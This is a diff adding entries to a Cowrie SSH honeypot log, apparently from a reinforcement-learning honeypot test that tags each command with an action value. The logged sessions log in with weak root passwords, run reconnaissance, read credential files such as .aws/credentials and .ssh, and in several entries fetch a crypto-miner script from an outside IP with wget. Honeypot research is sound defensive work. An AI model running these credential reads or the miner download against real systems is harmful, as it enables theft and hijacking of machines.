@@ -1797,3 +1797,92 @@
 {"eventid": "cowrie.command.input", "timestamp": "2026-09-07T15:38:31.000000Z", "session": "dqn_647df6d8", "src_ip": "192.168.1.105", "input": "whoami", "rl_action": 3, "delay": 0.0}
 {"eventid": "cowrie.command.input", "timestamp": "2026-09-07T15:38:31.000000Z", "session": "dqn_647df6d8", "src_ip": "192.168.1.190", "input": "id", "rl_action": 3, "delay": 0.0}
 {"eventid": "cowrie.command.input", "timestamp": "2026-09-07T15:38:31.000000Z", "session": "dqn_647df6d8", "src_ip": "192.168.1.96", "input": "cat /etc/passwd", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-07T15:44:44.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "uname -a", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-07T15:45:10.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "sudo -l", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-07T15:45:27.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "ls -la", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-23T12:40:32.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "uname -a", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-23T12:40:59.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "uname -a", "rl_action": 6, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-23T12:41:11.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "uname -a", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.session.connect", "session": "b64583e66277", "src_ip": "127.0.0.1", "src_port": 26487, "timestamp": "2026-09-23T12:43:50.000000Z"}
+{"eventid": "cowrie.login.success", "session": "b64583e66277", "username": "root", "password": "password123", "timestamp": "2026-09-23T12:44:06.000000Z"}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-23T12:44:23.000000Z", "session": "b64583e66277", "src_ip": "127.0.0.1", "input": "whoami", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-23T12:44:38.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "whoami", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-23T12:48:39.000000Z", "session": "b64583e66277", "src_ip": "127.0.0.1", "input": "uname -a", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-23T12:48:43.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "whoami", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-23T12:48:52.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "uname -a", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-23T13:14:35.000000Z", "session": "b64583e66277", "src_ip": "127.0.0.1", "input": "whoami", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-23T13:14:42.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "whoami", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-23T13:15:23.000000Z", "session": "b64583e66277", "src_ip": "127.0.0.1", "input": "uname -a", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-23T13:15:35.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "uname -a", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-23T13:16:04.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "uname -a", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-23T13:21:34.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "sudo -l", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-23T13:21:44.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "sudo -l", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-23T13:22:03.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "sudo -l", "rl_action": 4, "delay": 0.0}
+{"eventid": "cowrie.session.connect", "session": "2683411881fa", "src_ip": "127.0.0.1", "src_port": 30716, "timestamp": "2026-09-25T00:18:01.000000Z"}
+{"eventid": "cowrie.login.success", "session": "2683411881fa", "username": "root", "password": "password123", "timestamp": "2026-09-25T00:18:07.000000Z"}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-25T00:19:33.000000Z", "session": "2683411881fa", "src_ip": "127.0.0.1", "input": "whoami", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-09-25T00:20:02.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "whoami", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.session.closed", "session": "2683411881fa", "src_ip": "127.0.0.1", "timestamp": "2026-09-25T00:46:10.000000Z"}
+{"eventid": "cowrie.session.connect", "session": "f3c2f4852619", "src_ip": "127.0.0.1", "src_port": 49679, "timestamp": "2026-10-22T00:02:33.000000Z"}
+{"eventid": "cowrie.login.success", "session": "f3c2f4852619", "username": "root", "password": "password123", "timestamp": "2026-10-22T00:02:38.000000Z"}
+{"eventid": "cowrie.session.closed", "session": "f3c2f4852619", "src_ip": "127.0.0.1", "timestamp": "2026-10-22T00:06:00.000000Z"}
+{"eventid": "cowrie.session.connect", "session": "fe8f8557ab22", "src_ip": "127.0.0.1", "src_port": 48173, "timestamp": "2026-10-24T04:15:22.000000Z"}
+{"eventid": "cowrie.login.success", "session": "fe8f8557ab22", "username": "root", "password": "password@123", "timestamp": "2026-10-24T04:15:36.000000Z"}
+{"eventid": "cowrie.command.input", "timestamp": "2026-10-24T04:59:58.000000Z", "session": "fe8f8557ab22", "src_ip": "127.0.0.1", "input": "uname -a", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-10-24T05:00:08.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "uname -a", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-10-24T05:00:55.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "sudo -l", "rl_action": 2, "delay": 0.0}
+{"eventid": "cowrie.session.closed", "session": "fe8f8557ab22", "src_ip": "127.0.0.1", "timestamp": "2026-10-24T05:25:09.000000Z"}
+{"eventid": "cowrie.session.connect", "session": "e1ffb425a27c", "src_ip": "127.0.0.1", "src_port": 64186, "timestamp": "2026-10-29T05:37:42.000000Z"}
+{"eventid": "cowrie.login.success", "session": "e1ffb425a27c", "username": "root", "password": "password@123", "timestamp": "2026-10-29T05:37:49.000000Z"}
+{"eventid": "cowrie.session.closed", "session": "e1ffb425a27c", "src_ip": "127.0.0.1", "timestamp": "2026-10-29T06:21:56.000000Z"}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-12T15:41:41.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "whoami", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-12T15:41:48.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "whoami", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-12T15:41:52.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "whoami", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-12T15:42:08.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "uname -a", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-12T15:42:13.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "uname -a", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-12T15:42:18.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "uname -a", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-13T06:39:37.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "cat .aws/credentials", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-13T06:39:46.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "cat .aws/credentials", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-13T06:39:58.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "cat .aws/credentials", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-13T06:40:47.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "cat /proc/cpuinfo", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-13T06:41:03.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "cat /proc/cpuinfo", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-13T06:54:23.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "wget http://194.26.29.42/x86_miner.sh", "rl_action": 5, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-13T06:58:19.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "cat .aws/credentials", "rl_action": 5, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-13T06:58:37.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "wget http://194.26.29.42/x86_miner.sh", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-13T07:15:37.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "wget http://194.26.29.42/x86_miner.sh", "rl_action": 5, "delay": 0.0}
+{"eventid": "cowrie.session.connect", "session": "6cb47b984ecc", "src_ip": "127.0.0.1", "src_port": 33049, "timestamp": "2026-11-16T03:01:51.000000Z"}
+{"eventid": "cowrie.login.success", "session": "6cb47b984ecc", "username": "root", "password": "root", "timestamp": "2026-11-16T03:02:00.000000Z"}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-16T03:03:12.000000Z", "session": "6cb47b984ecc", "src_ip": "127.0.0.1", "input": "cat /proc/cpuinfo", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-16T03:03:35.000000Z", "session": "6cb47b984ecc", "src_ip": "127.0.0.1", "input": "sudo -l", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-16T03:03:50.000000Z", "session": "6cb47b984ecc", "src_ip": "127.0.0.1", "input": "ls -la", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-16T03:04:02.000000Z", "session": "6cb47b984ecc", "src_ip": "127.0.0.1", "input": "cat .aws/credentials", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-16T03:04:17.000000Z", "session": "6cb47b984ecc", "src_ip": "127.0.0.1", "input": "wget http://194.26.29.42/x86_miner.sh", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.session.closed", "session": "6cb47b984ecc", "src_ip": "127.0.0.1", "timestamp": "2026-11-16T03:04:29.000000Z"}
+{"eventid": "cowrie.session.connect", "session": "a0464f7ad503", "src_ip": "127.0.0.1", "src_port": 57225, "timestamp": "2026-11-16T03:20:49.000000Z"}
+{"eventid": "cowrie.session.closed", "session": "a0464f7ad503", "src_ip": "127.0.0.1", "timestamp": "2026-11-16T03:20:58.000000Z"}
+{"eventid": "cowrie.session.connect", "session": "3335570943b9", "src_ip": "127.0.0.1", "src_port": 16028, "timestamp": "2026-11-16T03:21:18.000000Z"}
+{"eventid": "cowrie.login.success", "session": "3335570943b9", "username": "root", "password": "root", "timestamp": "2026-11-16T03:21:21.000000Z"}
+{"eventid": "cowrie.session.connect", "session": "a47d1b915470", "src_ip": "127.0.0.1", "src_port": 33660, "timestamp": "2026-11-16T03:35:10.000000Z"}
+{"eventid": "cowrie.login.success", "session": "a47d1b915470", "username": "root", "password": "root", "timestamp": "2026-11-16T03:35:12.000000Z"}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-16T03:35:21.000000Z", "session": "a47d1b915470", "src_ip": "127.0.0.1", "input": "cat .ssh/credentials", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-16T03:35:30.000000Z", "session": "a47d1b915470", "src_ip": "127.0.0.1", "input": "ls .ssh", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-16T03:35:35.000000Z", "session": "a47d1b915470", "src_ip": "127.0.0.1", "input": "cat .ssh", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-16T03:36:14.000000Z", "session": "a47d1b915470", "src_ip": "127.0.0.1", "input": "\u001b[A\u001b[Bcat ..bash_history\u001b[D\u001b[D\u001b[D\u001b[D\u001b[D\u001b[D\u001b[D\u001b[D\u001b[D\u001b[D\u001b[D\u001b[D\u001b\u001b[B\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[t .bash_history", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-16T03:40:12.000000Z", "session": "test", "src_ip": "192.168.1.100", "input": "ls -la", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-16T03:40:12.000000Z", "session": "test", "src_ip": "192.168.1.100", "input": "cat .aws/credentials", "rl_action": 0, "delay": 0.0}
+{"eventid": "cowrie.session.connect", "session": "f0a2e7d4185c", "src_ip": "127.0.0.1", "src_port": 32437, "timestamp": "2026-11-16T05:13:37.000000Z"}
+{"eventid": "cowrie.login.success", "session": "f0a2e7d4185c", "username": "root", "password": "root", "timestamp": "2026-11-16T05:13:39.000000Z"}
+{"eventid": "cowrie.session.connect", "session": "8a219f35bc35", "src_ip": "127.0.0.1", "src_port": 43295, "timestamp": "2026-11-16T05:14:31.000000Z"}
+{"eventid": "cowrie.login.success", "session": "8a219f35bc35", "username": "root", "password": "root", "timestamp": "2026-11-16T05:14:33.000000Z"}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-16T05:14:42.000000Z", "session": "8a219f35bc35", "src_ip": "127.0.0.1", "input": "ls -la", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-16T05:14:54.000000Z", "session": "8a219f35bc35", "src_ip": "127.0.0.1", "input": "cat .aws/credentials", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-16T06:35:32.000000Z", "session": "8a219f35bc35", "src_ip": "127.0.0.1", "input": "sudo -l", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-16T06:48:49.000000Z", "session": "f0a2e7d4185c", "src_ip": "127.0.0.1", "input": "cat /proc/cpuinfo", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-16T06:49:08.000000Z", "session": "f0a2e7d4185c", "src_ip": "127.0.0.1", "input": "ls+", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-16T06:49:25.000000Z", "session": "f0a2e7d4185c", "src_ip": "127.0.0.1", "input": "\u001b[A\u001b[A\u001b[B\u001b[B\u001b[Bls -la", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-16T06:49:35.000000Z", "session": "f0a2e7d4185c", "src_ip": "127.0.0.1", "input": "ls", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-16T06:49:52.000000Z", "session": "f0a2e7d4185c", "src_ip": "127.0.0.1", "input": "sudo -l", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-16T06:51:18.000000Z", "session": "8a219f35bc35", "src_ip": "127.0.0.1", "input": "\u001b[A\u001b[A\u001b[A\u001b[B\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C\u001b[C ls -la", "rl_action": 3, "delay": 0.0}
+{"eventid": "cowrie.session.closed", "session": "8a219f35bc35", "src_ip": "127.0.0.1", "timestamp": "2026-11-16T07:27:26.000000Z"}
+{"eventid": "cowrie.session.closed", "session": "f0a2e7d4185c", "src_ip": "127.0.0.1", "timestamp": "2026-11-16T07:27:30.000000Z"}
+{"eventid": "cowrie.command.input", "timestamp": "2026-11-26T16:50:37.000000Z", "session": "playground-sess", "src_ip": "192.168.1.100", "input": "uname -a", "rl_action": 3, "delay": 0.0}
